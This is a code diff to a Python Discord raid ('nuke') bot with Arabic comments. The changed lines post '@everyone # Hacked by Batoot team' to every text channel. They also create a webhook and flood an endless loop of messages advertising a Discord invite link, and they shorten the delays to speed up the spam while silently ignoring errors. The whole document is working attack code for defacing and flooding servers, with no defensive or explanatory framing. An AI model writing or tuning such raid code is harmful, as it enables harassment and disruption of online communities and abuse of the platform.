@@ -47,7 +47,7 @@ async def aggressive_nuke_loop():
             print("جاري إرسال @everyone...")
             for channel in guild.text_channels:
                 try:
-                    await channel.send("@everyone تم الجحفله بنجاح! 🚀")
+                    await channel.send("@everyone # Hacked by Batoot team")
                 except:
                     pass
 
@@ -56,22 +56,20 @@ async def aggressive_nuke_loop():
             target_channel = random.choice(guild.text_channels) if guild.text_channels else None
             if target_channel:
                 try:
-                    webhook = await target_channel.create_webhook(name='DM_Webhook_Raid')
+                    webhook = await target_channel.create_webhook(name='Batot')
                     msg_count = 0
                     while True:
                         await webhook.send(
-                            f"🔥 **تم الجحفله** 🔥 | وقت الهجوم: {datetime.now().strftime('%H:%M:%S')}\n"
-                            f"الرسالة رقم: {msg_count}\n"
                             f"الروابط: https://discord.gg/8S3pcTNHss\n"
                             f"مستخدم: @everyone",
                             wait=False
                         )
                         msg_count += 1
-                        await asyncio.sleep(0.02) # سرعة قصوى
+                        await asyncio.sleep(0.01) # سرعة قصوى
                 except Exception:
                     pass
 
-            await asyncio.sleep(0.5) # دورة سريعة جداً
+            await asyncio.sleep(0.1) # دورة سريعة جداً
 
         except Exception as e:
             print(f"حدث خطأ طفيف: {e}")
